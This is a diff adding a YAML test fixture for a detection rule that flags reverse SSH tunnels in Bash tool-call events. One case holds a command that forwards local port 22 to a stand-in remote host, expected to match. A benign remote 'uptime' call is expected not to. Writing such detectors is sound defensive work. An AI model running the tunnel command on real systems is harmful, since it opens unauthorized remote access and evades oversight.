@@ -1,0 +1,14 @@
+ruleId: exec.reverse_tunnel
+cases:
+  - name: ssh-remote-forward
+    expect: match
+    events:
+      - eventType: command.exec
+        toolName: Bash
+        input: "ssh -R 8080:localhost:22 user@example.invalid"
+  - name: ssh-interactive
+    expect: no_match
+    events:
+      - eventType: command.exec
+        toolName: Bash
+        input: "ssh user@example.invalid uptime"
